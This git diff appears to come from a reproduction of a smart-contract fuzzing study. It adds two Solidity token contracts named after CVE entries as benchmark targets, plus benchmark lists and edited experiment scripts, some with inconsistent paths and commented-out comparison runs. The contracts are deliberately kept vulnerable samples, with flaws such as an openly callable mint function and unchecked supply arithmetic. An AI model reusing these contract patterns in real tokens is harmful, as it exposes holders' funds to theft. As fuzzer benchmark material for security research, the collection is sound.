+new file mode 100644
+index 0000000..5ee5597
+--- /dev/null
++++ b/benchmarks/B1_subset/sol/2018-13695.sol
+@@ -0,0 +1,301 @@
++pragma solidity ^0.4.14;
++
++
++
++
++
++contract SafeMath {
++  function safeMul(uint a, uint b) internal returns (uint) {
++    uint c = a * b;
++    assert(a == 0 || c / a == b);
++    return c;
++  }
++
++  function safeDiv(uint a, uint b) internal returns (uint) {
++    assert(b > 0);
++    uint c = a / b;
++    assert(a == b * c + a % b);
++    return c;
++  }
++
++  function safeSub(uint a, uint b) internal returns (uint) {
++    assert(b <= a);
++    return a - b;
++  }
++
++  function safeAdd(uint a, uint b) internal returns (uint) {
++    uint c = a + b;
++    assert(c>=a && c>=b);
++    return c;
++  }
++
++  function max64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a >= b ? a : b;
++  }
++
++  function min64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a < b ? a : b;
++  }
++
++  function max256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a >= b ? a : b;
++  }
++
++  function min256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a < b ? a : b;
++  }
++
++  function assert(bool assertion) internal {
++    if (!assertion) {
++      throw;
++    }
++  }
++}
++
++
++
++
++contract ERC20 {
++  uint public totalSupply;
++  function balanceOf(address who) constant returns (uint);
++  function allowance(address owner, address spender) constant returns (uint);
++
++  function transfer(address to, uint value) returns (bool ok);
++  function transferFrom(address from, address to, uint value) returns (bool ok);
++  function approve(address spender, uint value) returns (bool ok);
++  event Transfer(address indexed from, address indexed to, uint value);
++  event Approval(address indexed owner, address indexed spender, uint value);
++}
++
++
++
++
++contract StandardToken is ERC20, SafeMath {
++
++  /* Token supply got increased and a new owner received these tokens */
++  event Minted(address receiver, uint amount);
++
++  /* Actual balances of token holders */
++  mapping(address => uint) balances;
++
++  /* approve() allowances */
++  mapping (address => mapping (address => uint)) allowed;
++
++  /* Interface declaration */
++  function isToken() public constant returns (bool weAre) {
++    return true;
++  }
++
++  function transfer(address _to, uint _value) returns (bool success) {
++      
++    balances[msg.sender] = safeSub(balances[msg.sender], _value);
++    balances[_to] = safeAdd(balances[_to], _value);
++    Transfer(msg.sender, _to, _value);
++    return true;
++  }
++
++  function transferFrom(address _from, address _to, uint _value) returns (bool success) {
++      
++    uint _allowance = allowed[_from][msg.sender];
++
++    balances[_to] = safeAdd(balances[_to], _value);
++    balances[_from] = safeSub(balances[_from], _value);
++    allowed[_from][msg.sender] = safeSub(_allowance, _value);
++    Transfer(_from, _to, _value);
++    return true;
++  }
++
++  function balanceOf(address _owner) constant returns (uint balance) {
++    return balances[_owner];
++  }
++
++  function approve(address _spender, uint _value) returns (bool success) {
++
++    // To change the approve amount you first have to reduce the addresses`
++    //  allowance to zero by calling `approve(_spender, 0)` if it is not
++    //  already 0 to mitigate the race condition described here:
++    //  https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++    if ((_value != 0) && (allowed[msg.sender][_spender] != 0)) throw;
++
++    allowed[msg.sender][_spender] = _value;
++    Approval(msg.sender, _spender, _value);
++    return true;
++  }
++
++  function allowance(address _owner, address _spender) constant returns (uint remaining) {
++    return allowed[_owner][_spender];
++  }
++
++}
++
++
++
++
++
++
++
++contract CTest7 is StandardToken {
++  
++    
++    uint256 public rate = 0;
++    uint256 public check = 0;
++    
++    address public owner = msg.sender;
++    address public Founder1 = 0xB5D39A8Ea30005f9114Bf936025De2D6f353813E;
++    address public Founder2 = 0x00A591199F53907480E1f5A00958b93B43200Fe4;
++    address public Founder3 = 0x0d19C131400e73c71bBB2bC1666dBa8Fe22d242D;
++    
++	uint256 public tokenAmount;
++  
++    string public constant name = "CTest7 Token";
++    string public constant symbol = "CTest7";
++    uint8 public constant decimals = 18;  // 18 decimal places, the same as ETH.
++	
++
++
++  function mint(address receiver, uint amount) public {
++      
++      tokenAmount = ((msg.value*rate)/(1 ether));
++    
++    if (tokenAmount != amount || amount == 0 || receiver != msg.sender)
++    {
++        revert();
++    }
++    
++
++    totalSupply = totalSupply + (amount*1 ether);
++    balances[receiver] += (amount*1 ether);
++
++    // This will make the mint transaction appear in EtherScan.io
++    // We can remove this after there is a standardized minting event
++    Transfer(0, receiver, (amount*1 ether));
++  }
++
++  
++  
++	//This function is called when Ether is sent to the contract address
++	//Even if 0 ether is sent.
++    function () payable {
++             
++            
++            uint256 oldSupply = totalSupply;
++            totalSupply = (totalSupply/1 ether);
++            
++            
++            
++            //If all the tokens are gone, stop!
++            if (totalSupply > 999999)
++            {
++                revert();
++            }
++            
++
++            
++            //Set the price to 0.0003 ETH/CTest1
++            //$0.10 per
++            if (totalSupply < 25000)
++            {
++                rate = 3340;
++            }
++            
++            //Set the price to 0.0015 ETH/CTest1
++            //$0.50 per
++            if (totalSupply >= 25000)
++            {
++                rate = 668;
++            }
++            
++            //Set the price to 0.0030 ETH/CTest1
++            //$1.00 per
++            if (totalSupply >= 125000)
++            {
++                rate = 334;
++            }
++            
++            //Set the price to 0.0075 ETH/CTest1
++            //$2.50 per
++            if (totalSupply >= 525000)
++            {
++                rate = 134;
++            }
++            
++            
++           
++            
++            tokenAmount = 0;
++            tokenAmount = ((msg.value*rate)/(1 ether));
++            
++            
++            //Make sure they send enough to buy atleast 1 token.
++            if (tokenAmount < 0)
++            {
++                revert();
++            }
++            
++            
++            //Make sure someone isn't buying more than the remaining supply
++            check = 0;
++            
++            check = safeAdd(totalSupply, tokenAmount);
++            
++            if (check > 1000000)
++            {
++                revert();
++            }
++            
++            
++            //Make sure someone isn't buying more than the current tier
++            if (totalSupply < 25000 && check > 25000)
++            {
++                revert();
++            }
++            
++            //Make sure someone isn't buying more than the current tier
++            if (totalSupply < 125000 && check > 125000)
++            {
++                revert();
++            }
++            
++            //Make sure someone isn't buying more than the current tier
++            if (totalSupply < 525000 && check > 525000)
++            {
++                revert();
++            }
++            
++            
++            //Prevent any ETH address from buying more than 50 CTest1 during the pre-sale
++            uint256 senderBalance = (balances[msg.sender]/1 ether);
++            if ((senderBalance + tokenAmount) > 50 && totalSupply < 25000)
++            {
++                revert();
++            }
++            
++    
++            totalSupply = oldSupply;
++        	mint(msg.sender, tokenAmount);
++        	tokenAmount = 0;							//set the 'amount' var back to zero
++        	check = 0;
++        	rate = 0;
++        		
++        		
++        	Founder1.transfer((msg.value/3));					//Send the ETH
++        	Founder2.transfer((msg.value/3));					//Send the ETH
++        	Founder3.transfer((msg.value/3));					//Send the ETH
++    
++    }
++
++
++    //Burn all remaining tokens.
++    //Only contract creator can do this.
++    function Burn () {
++        
++        if (msg.sender == owner && totalSupply < 1000000)
++        {
++            totalSupply = 1000000;
++        } else {throw;}
++
++    }
++  
++  
++  
++}
+diff --git a/benchmarks/B1_subset/sol/2018-13722.sol b/benchmarks/B1_subset/sol/2018-13722.sol
+new file mode 100644
+index 0000000..609eebc
+--- /dev/null
++++ b/benchmarks/B1_subset/sol/2018-13722.sol
+@@ -0,0 +1,410 @@
++/*
++ * ERC20 interface
++ * see https://github.com/ethereum/EIPs/issues/20
++ */
++contract ERC20 {
++  uint public totalSupply;
++  function balanceOf(address who) constant returns (uint);
++  function allowance(address owner, address spender) constant returns (uint);
++
++  function transfer(address to, uint value) returns (bool ok);
++  function transferFrom(address from, address to, uint value) returns (bool ok);
++  function approve(address spender, uint value) returns (bool ok);
++  event Transfer(address indexed from, address indexed to, uint value);
++  event Approval(address indexed owner, address indexed spender, uint value);
++}
++
++
++
++/**
++ * Math operations with safety checks
++ */
++contract SafeMath {
++  function safeMul(uint a, uint b) internal returns (uint) {
++    uint c = a * b;
++    assert(a == 0 || c / a == b);
++    return c;
++  }
++
++  function safeDiv(uint a, uint b) internal returns (uint) {
++    assert(b > 0);
++    uint c = a / b;
++    assert(a == b * c + a % b);
++    return c;
++  }
++
++  function safeSub(uint a, uint b) internal returns (uint) {
++    assert(b <= a);
++    return a - b;
++  }
++
++  function safeAdd(uint a, uint b) internal returns (uint) {
++    uint c = a + b;
++    assert(c>=a && c>=b);
++    return c;
++  }
++
++  function max64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a >= b ? a : b;
++  }
++
++  function min64(uint64 a, uint64 b) internal constant returns (uint64) {
++    return a < b ? a : b;
++  }
++
++  function max256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a >= b ? a : b;
++  }
++
++  function min256(uint256 a, uint256 b) internal constant returns (uint256) {
++    return a < b ? a : b;
++  }
++
++  function assert(bool assertion) internal {
++    if (!assertion) {
++      throw;
++    }
++  }
++}
++
++
++
++/**
++ * Standard ERC20 token with Short Hand Attack and approve() race condition mitigation.
++ *
++ * Based on code by FirstBlood:
++ * https://github.com/Firstbloodio/token/blob/master/smart_contract/FirstBloodToken.sol
++ */
++contract StandardToken is ERC20, SafeMath {
++
++  /* Token supply got increased and a new owner received these tokens */
++  event Minted(address receiver, uint amount);
++
++  /* Actual balances of token holders */
++  mapping(address => uint) balances;
++
++  /* approve() allowances */
++  mapping (address => mapping (address => uint)) allowed;
++
++  /**
++   *
++   * Fix for the ERC20 short address attack
++   *
++   * http://vessenes.com/the-erc20-short-address-attack-explained/
++   */
++  modifier onlyPayloadSize(uint size) {
++     if(msg.data.length != size + 4) {
++       throw;
++     }
++     _;
++  }
++
++  function transfer(address _to, uint _value) onlyPayloadSize(2 * 32) returns (bool success) {
++    balances[msg.sender] = safeSub(balances[msg.sender], _value);
++    balances[_to] = safeAdd(balances[_to], _value);
++    Transfer(msg.sender, _to, _value);
++    return true;
++  }
++
++  function transferFrom(address _from, address _to, uint _value) returns (bool success) {
++    uint _allowance = allowed[_from][msg.sender];
++
++    // Check is not needed because safeSub(_allowance, _value) will already throw if this condition is not met
++    // if (_value > _allowance) throw;
++
++    balances[_to] = safeAdd(balances[_to], _value);
++    balances[_from] = safeSub(balances[_from], _value);
++    allowed[_from][msg.sender] = safeSub(_allowance, _value);
++    Transfer(_from, _to, _value);
++    return true;
++  }
++
++  function balanceOf(address _owner) constant returns (uint balance) {
++    return balances[_owner];
++  }
++
++  function approve(address _spender, uint _value) returns (bool success) {
++
++    // To change the approve amount you first have to reduce the addresses`
++    //  allowance to zero by calling `approve(_spender, 0)` if it is not
++    //  already 0 to mitigate the race condition described here:
++    //  https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++    if ((_value != 0) && (allowed[msg.sender][_spender] != 0)) throw;
++
++    allowed[msg.sender][_spender] = _value;
++    Approval(msg.sender, _spender, _value);
++    return true;
++  }
++
++  function allowance(address _owner, address _spender) constant returns (uint remaining) {
++    return allowed[_owner][_spender];
++  }
++
++  /**
++   * Atomic increment of approved spending
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   *
++   */
++  function addApproval(address _spender, uint _addedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++      uint oldValue = allowed[msg.sender][_spender];
++      allowed[msg.sender][_spender] = safeAdd(oldValue, _addedValue);
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++  /**
++   * Atomic decrement of approved spending.
++   *
++   * Works around https://github.com/ethereum/EIPs/issues/20#issuecomment-263524729
++   */
++  function subApproval(address _spender, uint _subtractedValue)
++  onlyPayloadSize(2 * 32)
++  returns (bool success) {
++
++      uint oldVal = allowed[msg.sender][_spender];
++
++      if (_subtractedValue > oldVal) {
++          allowed[msg.sender][_spender] = 0;
++      } else {
++          allowed[msg.sender][_spender] = safeSub(oldVal, _subtractedValue);
++      }
++      Approval(msg.sender, _spender, allowed[msg.sender][_spender]);
++      return true;
++  }
++
++}
++
++
++
++contract BurnableToken is StandardToken {
++
++  address public constant BURN_ADDRESS = 0;
++
++  /** How many tokens we burned */
++  event Burned(address burner, uint burnedAmount);
++
++  /**
++   * Burn extra tokens from a balance.
++   *
++   */
++  function burn(uint burnAmount) {
++    address burner = msg.sender;
++    balances[burner] = safeSub(balances[burner], burnAmount);
++    totalSupply = safeSub(totalSupply, burnAmount);
++    Burned(burner, burnAmount);
++  }
++}
++
++
++
++
++
++/**
++ * Upgrade agent interface inspired by Lunyr.
++ *
++ * Upgrade agent transfers tokens to a new contract.
++ * Upgrade agent itself can be the token contract, or just a middle man contract doing the heavy lifting.
++ */
++contract UpgradeAgent {
++
++  uint public originalSupply;
++
++  /** Interface marker */
++  function isUpgradeAgent() public constant returns (bool) {
++    return true;
++  }
++
++  function upgradeFrom(address _from, uint256 _value) public;
++
++}
++
++
++/**
++ * A token upgrade mechanism where users can opt-in amount of tokens to the next smart contract revision.
++ *
++ * First envisioned by Golem and Lunyr projects.
++ */
++contract UpgradeableToken is StandardToken {
++
++  /** Contract / person who can set the upgrade path. This can be the same as team multisig wallet, as what it is with its default value. */
++  address public upgradeMaster;
++
++  /** The next contract where the tokens will be migrated. */
++  UpgradeAgent public upgradeAgent;
++
++  /** How many tokens we have upgraded by now. */
++  uint256 public totalUpgraded;
++
++  /**
++   * Upgrade states.
++   *
++   * - NotAllowed: The child contract has not reached a condition where the upgrade can bgun
++   * - WaitingForAgent: Token allows upgrade, but we don't have a new agent yet
++   * - ReadyToUpgrade: The agent is set, but not a single token has been upgraded yet
++   * - Upgrading: Upgrade agent is set and the balance holders can upgrade their tokens
++   *
++   */
++  enum UpgradeState {Unknown, NotAllowed, WaitingForAgent, ReadyToUpgrade, Upgrading}
++
++  /**
++   * Somebody has upgraded some of his tokens.
++   */
++  event Upgrade(address indexed _from, address indexed _to, uint256 _value);
++
++  /**
++   * New upgrade agent available.
++   */
++  event UpgradeAgentSet(address agent);
++
++  /**
++   * Do not allow construction without upgrade master set.
++   */
++  function UpgradeableToken(address _upgradeMaster) {
++    upgradeMaster = _upgradeMaster;
++  }
++
++  /**
++   * Allow the token holder to upgrade some of their tokens to a new contract.
++   */
++  function upgrade(uint256 value) public {
++
++      UpgradeState state = getUpgradeState();
++      if(!(state == UpgradeState.ReadyToUpgrade || state == UpgradeState.Upgrading)) {
++        // Called in a bad state
++        throw;
++      }
++
++      // Validate input value.
++      if (value == 0) throw;
++
++      balances[msg.sender] = safeSub(balances[msg.sender], value);
++
++      // Take tokens out from circulation
++      totalSupply = safeSub(totalSupply, value);
++      totalUpgraded = safeAdd(totalUpgraded, value);
++
++      // Upgrade agent reissues the tokens
++      upgradeAgent.upgradeFrom(msg.sender, value);
++      Upgrade(msg.sender, upgradeAgent, value);
++  }
++
++  /**
++   * Set an upgrade agent that handles
++   */
++  function setUpgradeAgent(address agent) external {
++
++      if(!canUpgrade()) {
++        // The token is not yet in a state that we could think upgrading
++        throw;
++      }
++
++      if (agent == 0x0) throw;
++      // Only a master can designate the next agent
++      if (msg.sender != upgradeMaster) throw;
++      // Upgrade has already begun for an agent
++      if (getUpgradeState() == UpgradeState.Upgrading) throw;
++
++      upgradeAgent = UpgradeAgent(agent);
++
++      // Bad interface
++      if(!upgradeAgent.isUpgradeAgent()) throw;
++      // Make sure that token supplies match in source and target
++      if (upgradeAgent.originalSupply() != totalSupply) throw;
++
++      UpgradeAgentSet(upgradeAgent);
++  }
++
++  /**
++   * Get the state of the token upgrade.
++   */
++  function getUpgradeState() public constant returns(UpgradeState) {
++    if(!canUpgrade()) return UpgradeState.NotAllowed;
++    else if(address(upgradeAgent) == 0x00) return UpgradeState.WaitingForAgent;
++    else if(totalUpgraded == 0) return UpgradeState.ReadyToUpgrade;
++    else return UpgradeState.Upgrading;
++  }
++
++  /**
++   * Change the upgrade master.
++   *
++   * This allows us to set a new owner for the upgrade mechanism.
++   */
++  function setUpgradeMaster(address master) public {
++      if (master == 0x0) throw;
++      if (msg.sender != upgradeMaster) throw;
++      upgradeMaster = master;
++  }
++
++  /**
++   * Child contract can enable to provide the condition when the upgrade can begun.
++   */
++  function canUpgrade() public constant returns(bool) {
++     return true;
++  }
++
++}
++
++
++contract HYIPToken is BurnableToken, UpgradeableToken {
++
++  string public name;
++  string public symbol;
++  uint public decimals;
++  address public owner;
++
++  /** List of agents that are allowed to create new tokens */
++  mapping (address => bool) public mintAgents;
++
++  event MintingAgentChanged(address addr, bool state);
++
++  /**
++   * Create new tokens and allocate them to an address..
++   *
++   * Only callably by a crowdsale contract (mint agent).
++   */
++  function mint(address receiver, uint amount) onlyMintAgent public {
++    totalSupply = totalSupply + amount;
++    balances[receiver] = balances[receiver] + amount;
++
++    // This will make the mint transaction apper in EtherScan.io
++    // We can remove this after there is a standardized minting event
++    Transfer(0, receiver, amount);
++  }
++
++  /**
++   * Owner can allow a crowdsale contract to mint new tokens.
++   */
++  function setMintAgent(address addr, bool state) onlyOwner public {
++    mintAgents[addr] = state;
++    MintingAgentChanged(addr, state);
++  }
++
++  modifier onlyMintAgent() {
++    // Only crowdsale contracts are allowed to mint new tokens
++    if(!mintAgents[msg.sender]) {
++        throw;
++    }
++    _;
++  }
++
++  modifier onlyOwner() {
++    if (msg.sender != owner) {
++      throw;
++    }
++    _;
++  }
++
++  function HYIPToken(address _owner, string _name, string _symbol, uint _totalSupply, uint _decimals) UpgradeableToken(_owner) {
++    name = _name;
++    symbol = _symbol;
++    totalSupply = _totalSupply;
++    decimals = _decimals;
++
++    // Allocate initial balance to the owner
++    balances[_owner] = _totalSupply;
++    owner = _owner;
++  }
++}
+diff --git a/benchmarks/B4/abi/control-2018-13722.abi b/benchmarks/B4/abi/control-2018-13722.abi
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/B4/abi/variant-2018-13722.abi b/benchmarks/B4/abi/variant-2018-13722.abi
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/B4/bin/control-2018-13722.bin b/benchmarks/B4/bin/control-2018-13722.bin
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/B4/bin/variant-2018-13722.bin b/benchmarks/B4/bin/variant-2018-13722.bin
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/B4/sol/control-2018-13722.sol b/benchmarks/B4/sol/control-2018-13722.sol
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/B4/sol/variant-2018-13722.sol b/benchmarks/B4/sol/variant-2018-13722.sol
+deleted file mode 100644
+index e69de29..0000000
+diff --git a/benchmarks/assets/B1-cve.csv b/benchmarks/assets/B1-cve.csv
+index 2eebb1a..9af940d 100644
+--- a/benchmarks/assets/B1-cve.csv
++++ b/benchmarks/assets/B1-cve.csv
+@@ -36,6 +36,8 @@
+ 2018-13698,57,bd5
+ 2018-13703,152,1b84
+ 2018-13722,370,ede
++control-2018-13722,370,ede
++variant-2018-13722,370,ede
+ 2018-13777,161,907
+ 2018-13778,209,bfd
+ 2018-13779,139,1043
+diff --git a/benchmarks/assets/B1_subset.list b/benchmarks/assets/B1_subset.list
+new file mode 100644
+index 0000000..51c219c
+--- /dev/null
++++ b/benchmarks/assets/B1_subset.list
+@@ -0,0 +1,5 @@
++2018-11687,BitcoinRed
++2018-13144,HumanStandardToken
++2018-13325,GrowToken
++2018-13695,CTest7
++2018-13722,HYIPToken
+diff --git a/benchmarks/assets/B4.list b/benchmarks/assets/B4.list
+new file mode 100644
+index 0000000..e7ab094
+--- /dev/null
++++ b/benchmarks/assets/B4.list
+@@ -0,0 +1,3 @@
++control-2018-11687,BitcoinRed
++variant-2018-11687,BitcoinRed
++
+diff --git a/derive_value.py b/derive_value.py
+new file mode 100644
+index 0000000..13d5e54
+--- /dev/null
++++ b/derive_value.py
+@@ -0,0 +1,38 @@
++import sys
++
++def parse_for_CVE_total(plotfile):
++
++    f = open(plotfile, "r")
++    for line in f:
++        if line.startswith("60m"):
++            _, CVEs_str = line.split(" ")
++            num_CVEs = float(CVEs_str)
++    f.close()
++
++    return num_CVEs
++
++def calculate_percentage_increase(comp_num, base_num):
++    if base_num == 0:
++        return comp_num * 100
++    else:
++        return ((comp_num - base_num) / (base_num)) * 100
++
++
++
++def main():
++
++    dfa_plotfile = sys.argv[1]
++    nodfa_plotfile = sys.argv[2]
++
++    dfa_CVE_count = parse_for_CVE_total(dfa_plotfile)
++    nodfa_CVE_count = parse_for_CVE_total(nodfa_plotfile)
++
++    print(f"CVE count w/ data-flow analysis for 2 contracts: {dfa_CVE_count}")
++    print(f"CVE count w/ no analysis for 2 contracts:        {nodfa_CVE_count}")
++
++    percent_CVE_count_increase = calculate_percentage_increase(dfa_CVE_count, nodfa_CVE_count)
++
++    print(f"Percentage increase in CVE count using SMARTIAN dfa: {percent_CVE_count_increase:.2f}%")
++
++if __name__ == "__main__":
++    main()
+diff --git a/docker-setup/sFuzz/install_sFuzz.sh b/docker-setup/sFuzz/install_sFuzz.sh
+index a282c8e..a3f747d 100755
+--- a/docker-setup/sFuzz/install_sFuzz.sh
++++ b/docker-setup/sFuzz/install_sFuzz.sh
+@@ -10,6 +10,12 @@ cd /home/test/tools/sFuzz/sFuzz
+ git checkout eb690d4287af4c7dc0ecfce7447e4b4462775d55
+ patch -p1 < ../sFuzz.patch
+ 
++# Claude fixes start
++cat >> cmake/Hunter/config.cmake << 'EOF'
++
++hunter_config(Boost Version 1.65.1 URL "https://master.dl.sourceforge.net/project/boost/boost/1.65.1/boost_1_65_1.tar.bz2" SHA1 4a5b0c3c1b1b9a4d6cb6a6cc395e903e76f76720)
++# Claude fixes end
++
+ # Install dependencies
+ #sudo ./scripts/install_cmake.sh --prefix /usr/local
+ cd /home/test/tools/sFuzz/
+diff --git a/reproduction.sh b/reproduction.sh
+new file mode 100755
+index 0000000..f9a488d
+--- /dev/null
++++ b/reproduction.sh
+@@ -0,0 +1,52 @@
++#!/bin/bash
++# Script generated by Claude (Sonnet 5)
++set -u
++
++TIMESTAMP=$(date -u +%Y%m%dT%H%M%SZ)
++OUTDIR="run_${TIMESTAMP}"
++mkdir -p "$OUTDIR"
++
++START_ISO=$(date -u +"%Y-%m-%dT%H:%M:%S.%3NZ")
++
++/usr/bin/time -v -o "$OUTDIR/resource_usage.log" \
++    ./scripts/test_dfa_impact.sh 1 \
++    > "$OUTDIR/stdout.log" 2> "$OUTDIR/stderr.log"
++
++EXIT_STATUS=$?
++
++END_ISO=$(date -u +"%Y-%m-%dT%H:%M:%S.%3NZ")
++
++cat > "$OUTDIR/meta.json" <<EOF
++{
++    "start_time": "$START_ISO",
++    "end_time": "$END_ISO",
++    "exit_status": $EXIT_STATUS 
++}
++EOF
++
++echo "Exit status: $EXIT_STATUS"
++
++if [ "$EXIT_STATUS" -ne 0 ]; then
++    echo "WARNING: test_dfa_impact.sh exited non-zero ($EXIT_STATUS)." \
++         "Continuing with post-processing anyway, but check stderr.log." >&2
++fi
++
++if [ -d "output" ]; then
++    cp -r output "$OUTDIR/output"
++else
++    echo "ERROR: expected output/ directory not found in $(pwd)" >&2
++    exit 1
++fi
++
++python scripts/plot_b1_cve.py "$OUTDIR"/output/result-dfa-impact/dfa/* \
++    > "$OUTDIR"/dfa_b1_cve_count_data.txt
++
++# python scripts/plot_b1_cve.py "$OUTDIR"/output/result-dfa-impact/nodfa/* \
++#     > "$OUTDIR"/nodfa_b1_cve_count_data.txt
++
++# python derive_value.py \
++#     "$OUTDIR/dfa_b1_cve_count_data.txt" \
++#     "$OUTDIR/nodfa_b1_cve_count_data.txt" \
++#     > "$OUTDIR/run_${TIMESTAMP}_value.txt"
++
++echo "Done. All run artifacts are in $OUTDIR/"
+diff --git a/scripts/run_experiment.py b/scripts/run_experiment.py
+index 2c3535c..929f07f 100644
+--- a/scripts/run_experiment.py
++++ b/scripts/run_experiment.py
+@@ -2,9 +2,10 @@ import sys, os, subprocess, time
+ from subprocess import PIPE
+ from common import BASE_DIR, BENCHMARK_DIR
+ 
++
+ IMAGE_NAME = "smartian-artifact"
+-MAX_INSTANCE_NUM = 60
+-AVAILABLE_BENCHMARKS = ["B1", "B1-noarg", "B2", "B3"]
++MAX_INSTANCE_NUM = 2 # changed from 60 to 2 to be able to run in this Openstack instance
++AVAILABLE_BENCHMARKS = ["B1", "B1-noarg", "B1_subset", "B2", "B3", "B4", "B5", "B6", "B7", "B8"] # ADDED B1_subset, B4, B5, B6, B7, and B8
+ SUPPORTED_TOOLS = ["smartian", "sFuzz", "mythril"]
+ 
+ 
+@@ -82,7 +83,7 @@ def fetch_works(targets):
+ def spawn_containers(targets):
+     for i in range(len(targets)):
+         targ = targets[i][0]
+-        cmd = "docker run --rm -m=6g --cpuset-cpus=%d -it -d --name %s %s" % \
++        cmd = "docker run -v /home/smartian-user/Smartian:/home/test/tools/Smartian --rm -m=6g --cpuset-cpus=%d -it -d --name %s %s" % \
+                 (i, targ, IMAGE_NAME)
+         run_cmd(cmd)
+ 
+@@ -150,5 +151,6 @@ def main():
+         store_outputs(work_targets, outdir)
+         cleanup_containers(work_targets)
+ 
++
+ if __name__ == "__main__":
+     main()
+diff --git a/scripts/test_dfa_impact.sh b/scripts/test_dfa_impact.sh
+index c6ba7e0..d83a71f 100755
+--- a/scripts/test_dfa_impact.sh
++++ b/scripts/test_dfa_impact.sh
+@@ -9,7 +9,7 @@ if [ "$#" -ne 1 ]; then
+ fi
+ 
+ if ls $OUTDIR/B1-smartian-* 1> /dev/null 2>&1; then
+-    echo "$OUTDIR/B1-smartian-* exists, please remove it."
++    echo "$OUTDIR/B8_subset-smartian-* exists, please remove it."
+     exit 1
+ fi
+ 
+@@ -20,30 +20,47 @@ fi
+ 
+ mkdir -p $OUTDIR/result-dfa-impact
+ 
++# CHANGED B1 to B1_subset to use 2 randomly chosen contracts
++# ADDED FAILED CONTRACT (2018-13722) VARIATIONS TO TEST SMARTIAN FUZZING
++
+ # With both data-flow analyses enabled.
++# for i in $(seq $1); do
++#     python $SCRIPTDIR/run_experiment.py B1_subset smartian 3600
++# done
++# mkdir -p $OUTDIR/result-dfa-impact/dfa
++# mv $OUTDIR/B1_subset-smartian-* $OUTDIR/result-dfa-impact/dfa/
++
+ for i in $(seq $1); do
+     python $SCRIPTDIR/run_experiment.py B1 smartian 3600
+ done
+-mkdir -p $OUTDIR/result-dfa-impact/dfa
+-mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/dfa/
++mkdir -p $OUTDIR/result-dfa-impact/dfa/no-extended-fuzzing
++mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/dfa/no-extended-fuzzing/
+ 
+-# With only static data-flow analysis enabled.
+ for i in $(seq $1); do
+-    python $SCRIPTDIR/run_experiment.py B1 smartian 3600 --noddfa
++    python $SCRIPTDIR/run_experiment.py B1 smartian 3600 --useextendedfuzzing
+ done
+-mkdir -p $OUTDIR/result-dfa-impact/static
+-mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/static/
++mkdir -p $OUTDIR/result-dfa-impact/dfa/extended-fuzzing
++mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/dfa/extended-fuzzing/
++
++
++
++# With only static data-flow analysis enabled.
++# for i in $(seq $1); do
++#     python $SCRIPTDIR/run_experiment.py B1_subset smartian 3600 --noddfa
++# done
++# mkdir -p $OUTDIR/result-dfa-impact/static
++# mv $OUTDIR/B1_subset-smartian-* $OUTDIR/result-dfa-impact/static/
+ 
+ # With only dynamic data-flow analysis enabled.
+-for i in $(seq $1); do
+-    python $SCRIPTDIR/run_experiment.py B1 smartian 3600 --nosdfa
+-done
+-mkdir -p $OUTDIR/result-dfa-impact/dynamic
+-mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/dynamic/
++# for i in $(seq $1); do
++#     python $SCRIPTDIR/run_experiment.py B1_subset smartian 3600 --nosdfa
++# done
++# mkdir -p $OUTDIR/result-dfa-impact/dynamic
++# mv $OUTDIR/B1_subset-smartian-* $OUTDIR/result-dfa-impact/dynamic/
+ 
+ # Without any data-flow analysis.
+-for i in $(seq $1); do
+-    python $SCRIPTDIR/run_experiment.py B1 smartian 3600 "--noddfa --nosdfa"
+-done
+-mkdir -p $OUTDIR/result-dfa-impact/nodfa
+-mv $OUTDIR/B1-smartian-* $OUTDIR/result-dfa-impact/nodfa/
++# for i in $(seq $1); do
++#     python $SCRIPTDIR/run_experiment.py B1_subset smartian 3600 "--noddfa --nosdfa"
++# done
++# mkdir -p $OUTDIR/result-dfa-impact/nodfa
++# mv $OUTDIR/B1_subset-smartian-* $OUTDIR/result-dfa-impact/nodfa/
+diff --git a/smartian_eval.sh b/smartian_eval.sh
+new file mode 100755
+index 0000000..308f476
+--- /dev/null
++++ b/smartian_eval.sh
+@@ -0,0 +1,47 @@
++#!/bin/bash
++# Script generated by Claude (Sonnet 5)
++set -u
++
++TIMESTAMP=$(date -u +%Y%m%dT%H%M%SZ)
++OUTDIR="eval_${TIMESTAMP}"
++mkdir -p "$OUTDIR"
++
++START_ISO=$(date -u +"%Y-%m-%dT%H:%M:%S.%3NZ")
++
++/usr/bin/time -v -o "$OUTDIR/resource_usage.log" \
++    ./scripts/test_dfa_impact.sh 1 \
++    > "$OUTDIR/stdout.log" 2> "$OUTDIR/stderr.log"
++
++EXIT_STATUS=$?
++
++END_ISO=$(date -u +"%Y-%m-%dT%H:%M:%S.%3NZ")
++
++cat > "$OUTDIR/meta.json" <<EOF
++{
++    "start_time": "$START_ISO",
++    "end_time": "$END_ISO",
++    "exit_status": $EXIT_STATUS 
++}
++EOF
++
++echo "Exit status: $EXIT_STATUS"
++
++if [ "$EXIT_STATUS" -ne 0 ]; then
++    echo "WARNING: test_dfa_impact.sh exited non-zero ($EXIT_STATUS)." \
++         "Continuing with post-processing anyway, but check stderr.log." >&2
++fi
++
++if [ -d "output" ]; then
++    cp -r output "$OUTDIR/output"
++else
++    echo "ERROR: expected output/ directory not found in $(pwd)" >&2
++    exit 1
++fi
++
++python scripts/plot_b1_cve.py "$OUTDIR"/output/result-dfa-impact/dfa/* \
++    > "$OUTDIR"/dfa_b1_cve_count_data.txt
++
